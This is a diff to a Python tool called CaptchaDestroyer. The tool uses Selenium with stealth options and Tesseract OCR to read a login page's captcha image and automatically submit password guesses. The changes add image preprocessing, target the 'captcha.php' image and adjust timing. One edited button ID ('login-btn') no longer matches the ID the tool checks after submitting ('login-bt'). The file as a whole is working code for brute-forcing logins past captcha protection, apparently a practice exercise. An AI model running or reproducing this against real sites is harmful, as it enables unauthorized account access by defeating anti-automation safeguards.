@@ -1,3 +1,4 @@
+from typing import Optional
 from selenium.webdriver.common.by import By
 from selenium.common.exceptions import NoSuchElementException, TimeoutException
 from selenium import webdriver
@@ -14,20 +15,14 @@ import io
 
 
 BANNER = r"""
- ________  ________  ________  _________  ________  ___  ___  ________                              
-|\   ____\|\   __  \|\   __  \|\___   ___\\   ____\|\  \|\  \|\   __  \                             
-\ \  \___|\ \  \|\  \ \  \|\  \|___ \  \_\ \  \___|\ \  \\\  \ \  \|\  \                            
- \ \  \    \ \   __  \ \   ____\   \ \  \ \ \  \    \ \   __  \ \   __  \                           
-  \ \  \____\ \  \ \  \ \  \___|    \ \  \ \ \  \____\ \  \ \  \ \  \ \  \                          
-   \ \_______\ \__\ \__\ \__\        \ \__\ \ \_______\ \__\ \__\ \__\ \__\                         
- ___\|_______|\|__|\|__|\|__|  _______\|__|__\|_______|\|__|\|__|\|__|\|__|_ _______   ________     
-|\   ___ \|\  ___ \ |\   ____\|\___   ___\\   __  \|\   __  \    |\  \  /  /|\  ___ \ |\   __  \    
-\ \  \_|\ \ \   __/|\ \  \___|\|___ \  \_\ \  \|\  \ \  \|\  \   \ \  \/  / | \   __/|\ \  \|\  \   
- \ \  \ \\ \ \  \_|/_\ \_____  \   \ \  \ \ \   _  _\ \  \\\  \   \ \    / / \ \  \_|/_\ \   _  _\  
-  \ \  \_\\ \ \  \_|\ \|____|\  \   \ \  \ \ \  \\  \\ \  \\\  \   \/  /  /   \ \  \_|\ \ \  \\  \| 
-   \ \_______\ \_______\____\_\  \   \ \__\ \ \__\\ _\\ \_______\__/  / /      \ \_______\ \__\\ _\ 
-    \|_______|\|_______|\_________\   \|__|  \|__|\|__|\|_______|\___/ /        \|_______|\|__|\|__|
-                       \|_________|                             \|___|/                             
+ _______  _______  _______ _________ _______           _______ 
+(  ____ \(  ___  )(  ____ )\__   __/(  ____ \|\     /|(  ___  )
+| (    \/| (   ) || (    )|   ) (   | (    \/| )   ( || (   ) |
+| |      | (___) || (____)|   | |   | |      | (___) || (___) |
+| |      |  ___  ||  _____)   | |   | |      |  ___  ||  ___  |
+| |      | (   ) || (         | |   | |      | (   ) || (   ) |
+| (____/\| )   ( || )         | |   | (____/\| )   ( || )   ( |
+(_______/|/     \||/          )_(   (_______/|/     \||/     \|
 """
 
 
@@ -62,7 +57,6 @@ class CaptchaDestroyer:
         options.add_argument("--disable-dev-shm-usage")
         options.add_argument("--disable-cache")
         options.add_argument("--disable-gpu")
-
         driver = webdriver.Chrome(options=options)
 
         stealth(
@@ -77,17 +71,25 @@ class CaptchaDestroyer:
 
         return driver
 
-    def _get_captcha(self) -> str:
+    def _preprocess_image(self, image: bytes) -> Image.Image:
+        image = Image.open(io.BytesIO(image)).convert("L")
+        return image
+
+    def _get_captcha(self) -> Optional[str]:
         try:
             WebDriverWait(self.driver, 10).until(
-                EC.presence_of_element_located((By.TAG_NAME, "img"))
+                EC.presence_of_element_located(
+                    (By.CSS_SELECTOR, "img[src='captcha.php']")
+                )
             )
         except TimeoutException:
             print("Captcha did not load in time")
             return None
 
         try:
-            captcha_img_element = self.driver.find_element(By.TAG_NAME, "img")
+            captcha_img_element = self.driver.find_element(
+                By.CSS_SELECTOR, "img[src='captcha.php']"
+            )
         except NoSuchElementException:
             print(
                 f"Unable to find image element. Please ensure you have run self.driver.get on your target."
@@ -95,7 +97,8 @@ class CaptchaDestroyer:
             return None
 
         captcha_png = captcha_img_element.screenshot_as_png
-        image = Image.open(io.BytesIO(captcha_png))
+
+        image = self._preprocess_image(captcha_png)
         captcha_text = (
             pytesseract.image_to_string(
                 image,
@@ -125,11 +128,12 @@ class CaptchaDestroyer:
         pass_el.send_keys(password)
         captcha_el.send_keys(captcha_text)
 
-        self.driver.find_element(By.ID, "login-bt").click()
+        self.driver.find_element(By.ID, "login-btn").click()
 
     def _try_password(self, password):
         self.driver.get(self.target)
 
+        time.sleep(2)
         captcha_text = self._get_captcha()
         if not captcha_text:
             print(f"Failed to extract captcha for {password}")
@@ -138,8 +142,7 @@ class CaptchaDestroyer:
 
         self._submit_form(password, captcha_text)
 
-        time.sleep(2)
-
+        time.sleep(3)
         try:
             self.driver.find_element(By.ID, "login-bt")
             if "Captcha failed" in self.driver.page_source:
